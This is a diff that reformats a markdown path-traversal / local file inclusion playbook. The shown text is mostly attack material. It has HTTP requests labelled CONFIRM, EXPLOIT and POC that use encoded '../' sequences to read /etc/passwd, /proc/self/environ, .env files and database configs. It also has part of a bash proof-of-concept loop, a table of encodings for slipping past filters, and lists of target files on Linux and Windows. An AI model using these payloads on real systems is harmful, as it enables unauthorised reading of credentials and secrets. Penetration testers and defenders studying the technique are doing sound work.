@@ -84,19 +84,23 @@ REDIS_URL=redis://:password@redis.internal:6379
 ## Validation and Impact
 
 **CONFIRM:**
+
 ```http
 GET /assets/onboarding//..%2f..%2f..%2f..%2f..%2f..%2fetc/passwd HTTP/1.1
 Host: target.example.com
 ```
+
 `root:x:0:0:root:/root:/bin/bash` confirms Linux LFI.
 
 Windows:
+
 ```http
 GET /assets/static//..%5c..%5c..%5c..%5cwindows/win.ini HTTP/1.1
 Host: target.example.com
 ```
 
 **EXPLOIT:**
+
 ```http
 GET /assets/onboarding//..%2f..%2f..%2f..%2f..%2f..%2fproc/self/environ HTTP/1.1
 GET /assets/onboarding//..%2f..%2f..%2f..%2f..%2f..%2f.env HTTP/1.1
@@ -104,6 +108,7 @@ GET /assets/onboarding//..%2f..%2f..%2f..%2f..%2f..%2fapp/config/database.yml HT
 ```
 
 **POC:**
+
 ```bash
 TARGET="https://target.example.com"
 BASE="/assets/onboarding//..%2f..%2f..%2f..%2f..%2f..%2f"
@@ -126,7 +131,7 @@ done
 ## Encoding Variants
 
 | Payload | Encoding | Notes |
-|---------|----------|-------|
+| --------- | ---------- | ------- |
 | `..%2f` | Single URL encode `/` | Most common |
 | `..%252f` | Double URL encode | Bypasses single-pass decode + filter |
 | `..%c0%af` | Overlong UTF-8 (U+002F) | Older Java/.NET |
@@ -141,6 +146,7 @@ done
 ### Platform-Specific Target Files
 
 **Linux / Python:**
+
 ```
 ../../../../../../etc/passwd
 ../../../../../../proc/self/environ
@@ -155,6 +161,7 @@ done
 ```
 
 **Windows / IIS:**
+
 ```
 ..%5c..%5c..%5c..%5cwindows\win.ini
 ..%5c..%5c..%5cweb.config
@@ -164,6 +171,7 @@ done
 ```
 
 **Generic configs:**
+
 ```
 ../../../../../../.env
 ../../../../../../config.yaml
